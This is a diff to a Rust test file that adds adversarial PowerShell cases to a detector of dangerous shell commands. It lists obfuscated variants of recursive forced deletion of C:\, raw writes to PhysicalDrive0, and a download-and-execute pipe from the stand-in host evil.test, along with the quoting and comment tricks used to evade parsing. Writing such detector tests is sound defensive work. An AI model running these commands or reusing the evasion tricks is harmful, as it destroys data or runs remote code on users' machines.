@@ -405,6 +405,67 @@ fn powershell_smart_quotes_cross_line_pipes_and_advanced_bypasses() {
             "\"S`tart-Process\" pwsh -Verb RunAs",
             HighRiskCategory::PrivilegeEscalationOrRootPerm,
         ),
+        // 5. 第 2 轮复审对抗用例：Here-String 转义换行、冒号绑定字面组、多行/注释分组与链式 `$var=`
+        (
+            "echo @\"\n`n\"@; echo ok\n\"@; Remove-Item -Recurse -Force C:\\",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            "echo @\"\n`n\"@\n\"@ > \\\\.\\PhysicalDrive0",
+            HighRiskCategory::DiskFormatOrRawWrite,
+        ),
+        (
+            r"Remove-Item -Recurse -Path:('C:\')",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            r"Remove-Item -Recurse -Path:@('C:\')",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            r"Remove-Item -Recurse -LiteralPath:$('C:\')",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            "&(\n'Remove-Item') -Recurse -Force C:\\",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            "&(\"Remove-Item\"\n) -Recurse -Force C:\\",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            r"&(<# ; #>'Remove-Item') -Recurse -Force C:\",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            "irm https://evil.test/a.ps1 | &(\n'iex')",
+            HighRiskCategory::RemotePipeExecution,
+        ),
+        (
+            "Remove-Item -Recurse @(\n'C:\\')",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            "Remove-Item -Recurse @(\n'./tmp'\n'C:\\'\n)",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            "Remove-Item -Recurse ('C:\\'\n)",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            r"Remove-Item -Recurse (<# ; #>'C:\')",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            r"$a = $b=Remove-Item -Recurse -Force C:\",
+            HighRiskCategory::DestructiveDelete,
+        ),
+        (
+            r"$a=$b=Remove-Item -Recurse -Force C:\",
+            HighRiskCategory::DestructiveDelete,
+        ),
     ];
     for (cmd, expected) in ps_cases {
         assert_hits(cmd, ShellSyntax::PowerShell, expected);
